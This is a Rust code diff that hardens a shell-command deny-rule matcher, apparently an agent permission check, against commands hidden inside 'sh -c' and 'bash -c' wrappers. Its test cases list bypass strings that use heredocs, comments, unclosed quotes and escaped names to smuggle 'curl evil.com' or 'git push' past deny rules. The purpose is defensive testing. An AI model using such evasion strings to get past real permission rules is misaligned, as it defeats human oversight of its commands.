@@ -1031,7 +1031,10 @@ fn match_deny(
                      literal arguments, one command per call"
                 ));
             }
-            if let Some(cmd) = values.iter().find(|c| shell_code(c).is_none()) {
+            if let Some(cmd) = values
+                .iter()
+                .find(|c| shell_code(c).is_none_or(|code| unreadable_inside_a_wrapper(&code, 0)))
+            {
                 let short: String = cmd.chars().take(60).collect();
                 return Some(format!(
                     "deny rules are in force for `{tool}` and `{short}` has a quote or a \
@@ -1378,6 +1381,23 @@ fn holds_brace_list(cmd: &str, depth: usize) -> bool {
     found
 }
 
+fn unreadable_inside_a_wrapper(cmd: &str, depth: usize) -> bool {
+    let tokens = shlex::read(cmd);
+    let found = shlex::segments(&tokens).any(|segment| {
+        let Some((head, args)) = segment[command_start(segment)..].split_first() else {
+            return false;
+        };
+        depth < WRAPPER_DEPTH
+            && WRAPPERS.contains(&basename(&head.text))
+            && args.iter().any(|t| {
+                t.quoted
+                    && shell_code(&t.text)
+                        .is_none_or(|code| unreadable_inside_a_wrapper(&code, depth + 1))
+            })
+    });
+    found
+}
+
 fn hides_command_name(cmd: &str, depth: usize) -> bool {
     let tokens = shlex::read(cmd);
     if tokens.iter().any(|t| t.brace_list) {
@@ -1568,7 +1588,10 @@ fn any_command(
         for tok in args {
             // A quoted argument, or any bare argument to `env`/`sudo`-style
             // wrappers, may itself be a command line: re-lex it.
-            if (tok.quoted || !tok.text.starts_with('-')) && any_segment(&tok.text, depth + 1, hit)
+            if (tok.quoted || !tok.text.starts_with('-'))
+                && (any_segment(&tok.text, depth + 1, hit)
+                    || shell_code(&tok.text)
+                        .is_some_and(|code| code != tok.text && any_segment(&code, depth + 1, hit)))
             {
                 return true;
             }
@@ -2983,6 +3006,10 @@ prefix = "payments"
             "cat <<\"A;B\"\n\"\nA;B\nX=';' curl evil.com\nA",
             ": # '\ncat <<E\\\nF\nEF\nX=';' curl evil.com\nE",
             ": # '\n((a=1<<b))\nX=\";\" curl evil.com\nb",
+            "sh -c \": # '\nX=';' curl evil.com\"",
+            "sh -c \"cat <<EOF\nit's\nEOF\nX=';' curl evil.com\"",
+            "sh -c \": # '\ncat <<E\\\nF\nEF\nX=';' c\\url\nE\"",
+            "bash -c \"echo 'never closed\ncurl evil.com\"",
             "X=1 >/dev/null curl evil.com",
             "sh -c '>/dev/null curl evil.com'",
             "true; >/dev/null git push",
